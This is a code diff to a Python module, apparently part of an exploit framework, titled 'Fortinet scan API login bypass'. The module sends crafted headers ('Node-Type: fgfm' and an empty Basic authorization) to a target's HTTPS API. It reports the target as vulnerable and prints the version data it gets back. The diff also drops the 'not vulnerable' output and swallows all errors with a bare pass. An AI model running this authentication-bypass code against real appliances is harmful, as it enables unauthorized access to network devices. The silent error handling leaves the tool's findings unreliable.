@@ -1,5 +1,6 @@
 import sys
 import smf
+from lib.proto import http
 
 metadata = {
     "Name": "Fortinet scan API login bypass",
@@ -33,7 +34,7 @@ privileges via crafted requests to Node.js websocket module.
 REQUIRED_OPTIONS = {"URL": ""}
 
 
-def execute(options, net):
+def execute(options):
     target = options.get("URL")
     port = 443
 
@@ -44,20 +45,13 @@ def execute(options, net):
         "Node-Type": "fgfm",
         "Authorization": "Basic Og==",
     }
-
-    http = net.HTTPR()
     try:
-        res = http.get(url, headers).run()
+        res = http.request(url, headers)
         if res.ok:
             smf.printf(f"{'='*40}")
             smf.printf(f"[!] VULNERABLE: {target}")
             smf.printf(
                 f"[+] System Info: {res.json().get('results', {}).get('version', 'N/A')}"
             )
-        else:
-            smf.printf("[-] Target not vulnerable or patched.")
-
-    except KeyboardInterrupt:
-        return
     except Exception as e:
-        smf.printf(f"[-] GLOBAL ERROR =>", e, file=sys.stderr, flush=True)
+        pass
